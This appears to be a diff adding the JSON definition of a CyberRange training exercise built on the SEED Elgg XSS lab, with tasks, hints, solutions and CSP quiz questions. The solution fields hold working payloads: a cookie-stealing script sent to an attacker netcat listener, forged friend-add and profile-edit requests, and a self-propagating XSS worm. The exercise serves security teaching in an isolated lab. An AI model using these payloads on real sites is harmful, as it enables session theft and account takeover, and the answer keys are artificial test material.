@@ -1,0 +1,329 @@
+{
+  "title": "SEED XSS / Elgg Security Lab",
+  "description": "20-point CyberRangeCZ exercise based on the supplied SEED Labs Cross-Site Scripting Attack Lab.",
+  "prerequisites": [],
+  "outcomes": [
+    "Understand stored Cross-Site Scripting in a deliberately vulnerable web application.",
+    "Inspect HTTP requests and browser behavior with developer tools.",
+    "Demonstrate real cookie theft from a victim browser to an attacker-controlled listener in an isolated lab.",
+    "Understand forged requests, profile modification, and self-propagating XSS in the isolated lab.",
+    "Understand how Content Security Policy limits script execution.",
+    "Use per-sandbox flags released after server-side evidence checks."
+  ],
+  "state": "UNRELEASED",
+  "show_stepper_bar": true,
+  "levels": [
+    {
+      "title": "Introduction",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 2,
+      "minimal_possible_solve_time": null,
+      "content": "# Cross-Site Scripting Attack Lab — Elgg\n\nThis exercise is based on the SEED Labs Cross-Site Scripting (Elgg) lab. The goal is to understand how a vulnerable web application can allow injected JavaScript to execute in another user's browser, how HTTP requests are involved, how forged requests can change application state, how an XSS worm can propagate, and how CSP limits script execution.\n\n**Important — controlled lab only.** Work only inside the provided CyberRange sandbox. The payloads in this lab are real (including cookie theft), but they are only safe because the environment is an isolated set of VMs. Do **not** run any of these payloads against systems outside the lab.\n\n## Environment\n\n- `attacker`: SEED Linux workstation with Firefox and the usual command-line tools.\n- `web-server`: SEED Linux server running the vulnerable Elgg application and the CSP experiment.\n- Elgg: `http://www.seed-server.com`\n- CSP sites: `http://www.example32a.com`, `http://www.example32b.com`, `http://www.example32c.com`\n\nThe web application intentionally has the XSS input protections disabled for this exercise, matching the purpose of the supplied TP.\n\n## Student accounts\n\nUse these only inside the lab:\n\n| Account | Password |\n|---|---|\n| `admin` | `seedelgg` |\n| `alice` | `seedalice` |\n| `boby` | `seedboby` |\n| `charlie` | `seedcharlie` |\n| `samy` | `seedsamy` |\n\nYou should inspect HTTP requests with Firefox Developer Tools → Network.\n\n## Important\n\nEvery sandbox has its own generated flags. Do not copy answers from another student. The six submitted answers are unique to your sandbox."
+    },
+    {
+      "title": "Get Access",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 2,
+      "minimal_possible_solve_time": null,
+      "passkey": "start",
+      "cloud_content": "Your first task is to access the sandbox.\n\n1. In the topology, open **attacker** using the GUI.\n2. Log in with:\n   - username: `seed`\n   - password: `dees`\n3. Submit `start` to continue.\n\nThe web application is reachable from the attacker machine at `http://www.seed-server.com`.",
+      "local_content": "Your first task is to access the local sandbox environment.\n\n1. Open the **attacker** machine.\n2. Log in with username `seed` and password `dees`.\n3. Submit `start` to continue.\n\nThe web application is reachable from the attacker machine at `http://www.seed-server.com`."
+    },
+    {
+      "title": "Task 1 — Execute JavaScript in a victim context",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 8,
+      "minimal_possible_solve_time": null,
+      "answer": null,
+      "answer_variable_name": "task1_flag",
+      "content": "## Objective\n\nStore JavaScript in Samy's profile so it executes when Alice views it. This is stored XSS.\n\n1. Log in as `samy` / `seedsamy` and edit a profile field in Text/HTML mode.\n2. Store a script that calls `alert()` with a message containing the exact marker `LAB1_XSS_EXECUTED`.\n3. In a separate browser session, log in as `alice` / `seedalice` and visit Samy's profile.\n4. The alert must actually pop up in Alice's browser. Once it has, close it: the Task 1 verification flag appears at the bottom right (refresh if it does not). Storing the marker alone is not enough.\n\nCyberRangeCZ controls access to the next task. This lab does not issue browser flag cookies and does not use a custom progression endpoint.",
+      "max_score": 3,
+      "solution": "Payload to store in Samy's About field:\n\n```html\n<script>alert('LAB1_XSS_EXECUTED');</script>\n```\n\nSteps: save the payload as `samy`, log in as `alice`, open Samy's profile, close the alert that pops up, then read the Task 1 flag from the page.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Find the injection point",
+          "content": "Look for the profile field that accepts HTML when Text/HTML mode is selected (About Me / description).",
+          "hint_penalty": 0.25,
+          "order": 0
+        },
+        {
+          "title": "Think about the victim",
+          "content": "Your JavaScript must execute in Alice's browser, not just while editing Samy's profile.",
+          "hint_penalty": 0.5,
+          "order": 1
+        },
+        {
+          "title": "Marker",
+          "content": "The flag is released only when `alert()` actually runs in Alice's browser on Samy's profile with a message containing `LAB1_XSS_EXECUTED`.",
+          "hint_penalty": 1,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Task 2 — Steal Alice's cookies",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 12,
+      "minimal_possible_solve_time": null,
+      "answer": null,
+      "answer_variable_name": "task2_flag",
+      "content": "## Objective\n\nUse stored XSS to make Alice's browser send her cookies to a listener running on the **attacker** VM. This is real cookie theft, performed only inside the isolated lab.\n\n## What to do\n\n1. On the **attacker** VM, start a listener on port `5555` and keep it running.\n2. Log in as `samy` / `seedsamy` and edit the About Me field in Text/HTML mode.\n3. Inject a script that makes Alice's browser request an image whose URL contains `document.cookie` and points at your listener.\n4. Save the profile, then log in as `alice` / `seedalice` and open Samy's profile. Alice's browser will fetch the URL, and your listener terminal will show an HTTP request containing her cookies.\n5. Copy the cookie string from the listener output.\n\n## Submit\n\nPaste the cookie string captured by the listener. The Task 2 verification flag is released once the server-side check sees the expected evidence in Samy's profile.\n\n**Lab only:** this payload reads the victim's cookies. Only run it against the provided VMs.",
+      "max_score": 7,
+      "solution": "Listener on the attacker VM:\n\n```bash\nnc -lknv 5555\n```\n\nPayload to store in Samy's About field (fill `<ATTACKER_IP>`):\n\n```html\n<script>\ndocument.write('<img src=\"http://<ATTACKER_IP>:5555/?c=' + escape(document.cookie) + '\">');\n</script>\n```\n\n- `<ATTACKER_IP>` → the attacker VM's IP address. On the attacker VM, run `ip a` (or `ifconfig`) and use the address on the interface that can reach the web server.\n- The `escape(document.cookie)` part URL-encodes the cookie so it survives the query string.\n\nSteps: start `nc`, save the payload as `samy`, log in as `alice`, open Samy's profile, watch the `nc` terminal for the request, copy the cookie string after `/?c=`, and submit it.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Listener location",
+          "content": "The listener runs on the **attacker** VM, not on the web server. Think about which netcat options let it stay listening after a connection.",
+          "hint_penalty": 0.25,
+          "order": 0
+        },
+        {
+          "title": "Attacker IP",
+          "content": "The victim's browser must be able to reach your listener. Find the attacker VM's IP address on the interface that can reach the web server.",
+          "hint_penalty": 0.5,
+          "order": 1
+        },
+        {
+          "title": "Exfiltration technique",
+          "content": "An image tag can trigger a cross-origin GET request without needing CORS. The browser fetches the URL when the profile is rendered — you need to build the URL at view time, not at save time.",
+          "hint_penalty": 1,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Task 3 — Forge a friend request",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": null,
+      "answer_variable_name": "task4_flag",
+      "content": "## Objective\n\nMake the victim's browser issue the same request Elgg normally sends when a user adds a friend, so that Samy is added to Alice's friends without her choosing to.\n\n## What to do\n\n1. Log in as `alice` and open Firefox DevTools (**F12**) → **Network**.\n2. Add any user as a friend by hand and watch the request Elgg sends. Note the URL, the target user's GUID, and Elgg's security parameters.\n3. Those security parameters are also available to page scripts, so your injected code can read the current values at view time.\n4. From Samy's stored XSS, forge that same request from Alice's browser, targeting Samy's GUID.\n5. Open Alice's **Friends** page and confirm Samy is listed.\n\n## Submit\n\nThe Task 3 verification value shown on the page once Samy is in Alice's friends. If it does not appear immediately, refresh the page.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
+      "max_score": 3,
+      "solution": "Payload to store in Samy's About field (fill `<SAMY_GUID>`):\n\n```html\n<script>\nfetch('/action/friends/add?friend=<SAMY_GUID>&__elgg_ts=' + elgg.security.token.__elgg_ts +\n      '&__elgg_token=' + elgg.security.token.__elgg_token,\n      { credentials: 'same-origin' });\n</script>\n```\n\n- `<SAMY_GUID>` → Samy's user GUID. Get it by adding Samy as a friend by hand while logged in as Alice and reading the `friend=` parameter from the captured request.\n- The tokens are read live from `elgg.security.token.*` at view time, so they do not need to be copied from Network.\n\nHard-coded token variant (replace the two token reads with literal values from the capture):\n\n```html\n<script>\nfetch('/action/friends/add?friend=<SAMY_GUID>&__elgg_ts=<ELGG_TS>&__elgg_token=<ELGG_TOKEN>', { credentials: 'same-origin' });\n</script>\n```\n\nHard-coded tokens must be current for Alice's session or the request returns `403`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Observe first",
+          "content": "Perform a legitimate friend-add while the Network panel is open. Note the full URL, especially the parameter that identifies the target user.",
+          "hint_penalty": 0.25,
+          "order": 0
+        },
+        {
+          "title": "Target GUID",
+          "content": "The target's GUID is the number after `friend=` in the captured request. It varies per sandbox — always read it from your own capture.",
+          "hint_penalty": 0.5,
+          "order": 1
+        },
+        {
+          "title": "Tokens",
+          "content": "The captured request carries Elgg's timestamp and token parameters. They are also exposed to page scripts, so the payload can read the current viewer's values at view time instead of hard-coding them.",
+          "hint_penalty": 1,
+          "order": 2
+        },
+        {
+          "title": "Check the result",
+          "content": "After Alice views Samy's profile, open Alice's Friends page. If Samy is not listed, check the Network tab for the forged request — a `403` means the token or session is wrong.",
+          "hint_penalty": 1,
+          "order": 3
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Task 4 — Modify the victim profile",
+      "level_type": "TRAINING_LEVEL",
+      "order": 5,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": null,
+      "answer_variable_name": "task5_flag",
+      "content": "## Objective\n\nForge a profile-update request from the victim's browser, so your script changes Alice's own profile.\n\n## What to do\n\n1. As `alice`, with DevTools → **Network** open, edit your own profile once and inspect the **POST** to `.../action/profile/edit`. Note its parameters: the display name, the About Me field and its matching access level, the profile owner GUID, and Elgg's security parameters.\n2. From Samy's stored XSS, build an Ajax **POST** (`XMLHttpRequest` with `Content-Type: application/x-www-form-urlencoded`) that reproduces that request against Alice's account.\n3. Set Alice's **About Me** so that it contains the exact marker `LAB5_PROFILE_UPDATED`.\n4. Send the request with the page's current tokens, then reload Alice's profile to confirm the marker is there.\n\n## Submit\n\nThe Task 4 verification value shown once Alice's profile contains the marker.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
+      "max_score": 3,
+      "solution": "Payload to store in Samy's About field (fill `<ALICE_GUID>`; tokens are read live):\n\n```html\n<script>\n(function(){\n  var body = '__elgg_token=' + encodeURIComponent(elgg.security.token.__elgg_token)\n           + '&__elgg_ts=' + encodeURIComponent(elgg.security.token.__elgg_ts)\n           + '&guid=<ALICE_GUID>'\n           + '&name=Alice'\n           + '&description=LAB5_PROFILE_UPDATED'\n           + '&accesslevel%5Bdescription%5D=2'\n           + '&briefdescription=&accesslevel%5Bbriefdescription%5D=2'\n           + '&location=&accesslevel%5Blocation%5D=2'\n           + '&interests=&accesslevel%5Binterests%5D=2'\n           + '&skills=&accesslevel%5Bskills%5D=2'\n           + '&contactemail=&accesslevel%5Bcontactemail%5D=2'\n           + '&phone=&accesslevel%5Bphone%5D=2'\n           + '&mobile=&accesslevel%5Bmobile%5D=2'\n           + '&website=&accesslevel%5Bwebsite%5D=2'\n           + '&twitter=&accesslevel%5Btwitter%5D=2';\n\n  var xhr = new XMLHttpRequest();\n  xhr.open('POST', '/action/profile/edit', true);\n  xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');\n  xhr.withCredentials = true;\n  xhr.send(body);\n})();\n</script>\n```\n\n- `<ALICE_GUID>` → Alice's user GUID. Capture a real profile-edit POST as Alice and read the `guid` field.\n\nHard-coded token variant: replace the two `encodeURIComponent(elgg.security.token.*)` expressions with `<ELGG_TOKEN>` and `<ELGG_TS>` from your capture. Hard-coded tokens must be current for Alice's session or the request returns `403`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Compare requests",
+          "content": "Capture a normal profile update as Alice before constructing the malicious request. Note every form field the body contains and the access-level entries.",
+          "hint_penalty": 0.25,
+          "order": 0
+        },
+        {
+          "title": "Target GUID",
+          "content": "The forged request must target Alice's account, not Samy's. Read the `guid` field from the captured profile-edit POST.",
+          "hint_penalty": 0.5,
+          "order": 1
+        },
+        {
+          "title": "Tokens",
+          "content": "The captured POST carries Elgg's timestamp and token. The payload can read the current viewer's values at view time rather than hard-coding them.",
+          "hint_penalty": 1,
+          "order": 2
+        },
+        {
+          "title": "Marker and access level",
+          "content": "The description must contain `LAB5_PROFILE_UPDATED`, and the matching access-level entry should be public so the checker can see the marker.",
+          "hint_penalty": 1,
+          "order": 3
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Task 5 — Build a self-propagating XSS worm",
+      "level_type": "TRAINING_LEVEL",
+      "order": 6,
+      "estimated_duration": 12,
+      "minimal_possible_solve_time": null,
+      "answer": null,
+      "answer_variable_name": "task6_flag",
+      "content": "## Objective\n\nTurn the previous attack into a self-propagating worm: when Alice views Samy's infected profile, the code copies itself into Alice's profile, so the next person who views Alice is infected too.\n\n## What to do\n\nUse the **DOM approach** (the worm reads its own code from the page, no external file):\n\n1. Give your injected script an id so it can find itself in the DOM.\n2. Inside the script, read your own source back from the DOM, rebuild the full script element as a string, and URL-encode it before sending.\n3. Keep the Task 4 profile-update POST, but set the victim's **About Me** to the rebuilt worm code plus the marker `LAB6_XSS_WORM`.\n4. When Alice views Samy's profile, the worm runs, writes itself (with the marker) into Alice's profile, and stays functional for the next viewer.\n\n## Submit\n\nThe Task 5 verification value shown once Alice's profile contains a `<script>` and the `LAB6_XSS_WORM` marker.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
+      "max_score": 2,
+      "solution": "Payload to store in Samy's About field. The target GUID must be the current viewer's GUID, looked up live:\n\n```html\n<script id=\"worm\">\n(function(){\n  var code = document.getElementById('worm').innerHTML;\n  var worm = '<script id=\"worm\">' + code + '</' + 'script>';\n  var payload = worm + '\\nLAB6_XSS_WORM';\n\n  var body = '__elgg_token=' + encodeURIComponent(elgg.security.token.__elgg_token)\n           + '&__elgg_ts=' + encodeURIComponent(elgg.security.token.__elgg_ts)\n           + '&guid=' + elgg.session.user.guid\n           + '&name=' + encodeURIComponent(elgg.session.user.name)\n           + '&description=' + encodeURIComponent(payload)\n           + '&accesslevel%5Bdescription%5D=2';\n\n  var xhr = new XMLHttpRequest();\n  xhr.open('POST', '/action/profile/edit', true);\n  xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');\n  xhr.withCredentials = true;\n  xhr.send(body);\n})();\n</script>\n```\n\n- Target GUID = `elgg.session.user.guid`. Do **not** hard-code Alice's GUID — a hard-coded GUID makes the worm a one-shot CSRF that can only ever rewrite one profile.\n- The `'</' + 'script>'` split is intentional: it stops the browser from closing the outer script early.\n- `LAB6_XSS_WORM` is appended after the rebuilt worm so the checker detects the marker on every infected profile.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Self-copy",
+          "content": "The DOM approach retrieves the contents of the script element and reconstructs the surrounding tags. No external file is needed — the worm carries its own code.",
+          "hint_penalty": 0.25,
+          "order": 0
+        },
+        {
+          "title": "Target GUID",
+          "content": "The target must be the current viewer, not a fixed user. Think about which Elgg object exposes the logged-in user's identity to page scripts.",
+          "hint_penalty": 0.25,
+          "order": 1
+        },
+        {
+          "title": "Marker",
+          "content": "The propagated code must contain `LAB6_XSS_WORM` on every infected profile.",
+          "hint_penalty": 0.5,
+          "order": 2
+        },
+        {
+          "title": "Verify propagation",
+          "content": "After Alice views Samy's profile, check Alice's profile source for the marker. Then log in as a different user, view Alice's profile, and check that user's profile too — that proves the worm spread.",
+          "hint_penalty": 0.5,
+          "order": 3
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+  "title": "Task 6.1 — What does CSP protect?",
+  "level_type": "ASSESSMENT_LEVEL",
+  "order": 8,
+  "estimated_duration": 2,
+  "max_score": 0.5,
+  "questions": [
+    {
+      "question_type": "MCQ",
+      "text": "What is the primary purpose of Content Security Policy?",
+      "points": 0.5,
+      "penalty": 0,
+      "answer_required": true,
+      "choices": [
+        { "text": "Encrypt communication between the browser and the server.", "correct": false, "order": 0 },
+        { "text": "Control which resources the browser is allowed to load and execute.", "correct": true, "order": 1 },
+        { "text": "Prevent users from accessing external websites.", "correct": false, "order": 2 },
+        { "text": "Automatically remove malicious JavaScript from the server.", "correct": false, "order": 3 }
+      ]
+    }
+  ]
+},
+{
+  "title": "Task 6.2 — Understand CSP nonces",
+  "level_type": "ASSESSMENT_LEVEL",
+  "order": 9,
+  "estimated_duration": 2,
+  "max_score": 0.75,
+  "questions": [
+    {
+      "question_type": "MCQ",
+      "text": "A CSP policy allows 'nonce-abc123'. An inline script has nonce=\"xyz789\". What should the browser do?",
+      "points": 0.75,
+      "penalty": 0,
+      "answer_required": true,
+      "choices": [
+        { "text": "Execute it because all inline scripts are allowed.", "correct": false, "order": 0 },
+        { "text": "Execute it because every nonce is valid.", "correct": false, "order": 1 },
+        { "text": "Block it because its nonce does not match the policy.", "correct": true, "order": 2 },
+        { "text": "Execute it only if JavaScript is enabled.", "correct": false, "order": 3 }
+      ]
+    }
+  ]
+},
+{
+  "title": "Task 6.3 — Identify trusted script sources",
+  "level_type": "ASSESSMENT_LEVEL",
+  "order": 10,
+  "estimated_duration": 2,
+  "max_score": 0.75,
+  "questions": [
+    {
+      "question_type": "MCQ",
+      "text": "CSP: script-src 'self' https://trusted.example.com. Which external script is authorized?",
+      "points": 0.75,
+      "penalty": 0,
+      "answer_required": true,
+      "choices": [
+        { "text": "https://trusted.example.com/app.js", "correct": true, "order": 0 },
+        { "text": "https://unknown.example.net/app.js", "correct": false, "order": 1 },
+        { "text": "http://malicious.example.org/app.js", "correct": false, "order": 2 },
+        { "text": "https://another-site.example/app.js", "correct": false, "order": 3 }
+      ]
+    }
+  ]
+},
+    {
+      "title": "Final Review",
+      "level_type": "INFO_LEVEL",
+      "order": 11,
+      "estimated_duration": 2,
+      "minimal_possible_solve_time": null,
+      "content": "# Submission checklist\n\nYou should be able to explain:\n\n- what stored XSS is;\n- why the same-origin context matters;\n- why browser-readable cookies may be exposed to scripts;\n- how a browser can be induced to send an HTTP request;\n- why application security tokens matter for state-changing requests;\n- how a self-propagating XSS worm copies code into another profile;\n- what Content Security Policy does;\n- how `script-src`, `'self'`, and nonces control script execution;\n- why trusting an external script origin creates a security trust boundary.\n\n**Key takeaway:** CSP is a defense-in-depth measure. It should complement, not replace, secure input handling, output encoding, and sound application design."
+    }
+  ],
+  "estimated_duration": 70,
+  "variant_sandboxes": true
+}
